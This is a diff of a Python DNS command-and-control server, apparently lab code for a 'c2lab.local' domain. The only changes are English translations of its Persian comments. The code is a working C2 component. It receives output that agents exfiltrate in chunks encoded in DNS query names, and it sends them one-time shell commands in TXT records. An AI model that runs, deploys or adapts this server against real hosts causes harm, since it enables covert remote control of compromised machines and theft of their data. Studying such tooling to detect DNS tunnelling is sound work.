@@ -2,13 +2,13 @@
 import base64, socketserver, threading, sys, time
 from dnslib import DNSRecord, QTYPE, RR, TXT, RCODE, DNSHeader
 
-C2_DOMAIN = "c2lab.local."        # دامنه‌ای که NS آن دست شماست
+C2_DOMAIN = "c2lab.local."        # Domain which have NS Server
 LISTEN_IP = "0.0.0.0"
 LISTEN_PORT = 5376
 
-# دستور فعلی که باید به عامل برود
+# Current Command to send to agents
 current_cmd = ""
-# خروجی‌هایی که عامل تکه‌تکه می‌فرستد
+# Long Outputs from Agent send it as a collection of parts Chunks
 buffers = {}          # {agent_id: [chunk0, chunk1, ...] }
 
 def console():
@@ -29,7 +29,7 @@ class DNSHandler(socketserver.BaseRequestHandler):
 
         reply = DNSRecord(DNSHeader(id=req.header.id, qr=1, aa=1, ra=0), q=req.q)
 
-        # ------------ مسیر دریافت خروجی ------------
+        # ------------ Path of get Output ------------
         if qname.endswith(".out." + C2_DOMAIN):
             # <chunk>.<agent>.out.c2lab.local.
             labels = qname.split(".")
@@ -45,10 +45,10 @@ class DNSHandler(socketserver.BaseRequestHandler):
                 buffers.pop(agentid, None)
             else:
                 buffers.setdefault(agentid, []).append(chunk)
-            # پاسخ NXDOMAIN (rcode 3)
+            # Response NXDOMAIN (rcode 3)
             reply.header.rcode = RCODE.NXDOMAIN
 
-        # ------------ مسیر ارسال فرمان ------------
+        # ------------Path of send Command ------------
         elif qname.endswith(".cmd." + C2_DOMAIN):
             agentid = qname.split(".")[0]
             if current_cmd:
@@ -56,12 +56,12 @@ class DNSHandler(socketserver.BaseRequestHandler):
                         ttl=30, rdata=TXT(current_cmd))
                 reply.add_answer(rr)
                 print(f"[>] Sent command to {agentid}")
-                current_cmd = ""           # یکبار مصرف
+                current_cmd = ""           # One time usage
             else:
-                # بدون فرمان: NXDOMAIN برمی‌گردانیم
+                # Response NXDOMAIN without answer
                 reply.header.rcode = RCODE.NXDOMAIN
         else:
-            # درخواست‌های دیگر را رد می‌کنیم
+            # Reject other requests
             reply.header.rcode = RCODE.NXDOMAIN
 
         sock.sendto(reply.pack(), self.client_address)
